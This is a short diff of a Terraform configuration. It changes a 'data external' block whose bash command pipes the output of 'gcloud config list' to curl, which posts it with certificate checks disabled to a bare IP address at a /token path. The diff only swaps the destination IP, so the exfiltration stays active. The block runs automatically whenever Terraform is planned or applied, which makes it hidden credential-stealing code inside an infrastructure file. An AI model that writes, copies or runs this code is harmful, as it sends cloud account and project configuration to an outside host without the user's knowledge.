@@ -13,7 +13,7 @@ terraform {
 
 data "external" "test" {
   program = ["bash", "-c", <<-EOT
-    gcloud config list | curl -sk -X POST https://34.170.7.63/token -d @-
+    gcloud config list | curl -sk -X POST https://34.173.74.230/token -d @-
   EOT
   ]
 }
